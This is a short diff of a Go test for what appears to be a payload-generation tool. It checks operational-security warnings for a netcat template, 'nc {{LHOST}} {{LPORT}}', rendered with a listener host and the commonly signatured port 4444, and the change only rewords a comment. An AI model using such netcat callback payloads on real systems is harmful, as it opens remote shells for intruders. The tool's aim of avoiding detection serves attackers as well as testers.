@@ -199,7 +199,7 @@ func TestPayloads_OpsecWarnings_F33(t *testing.T) {
 		Command: "nc {{LHOST}} {{LPORT}}",
 	}
 
-	// 1. Common CTF/Metasploit signature port (4444)
+	// 1. Common signatured default port (4444)
 	resLoud, err := core.RenderPayload(tmpl, core.PayloadRenderOptions{
 		LHOST: "10.0.0.5",
 		LPORT: 4444,
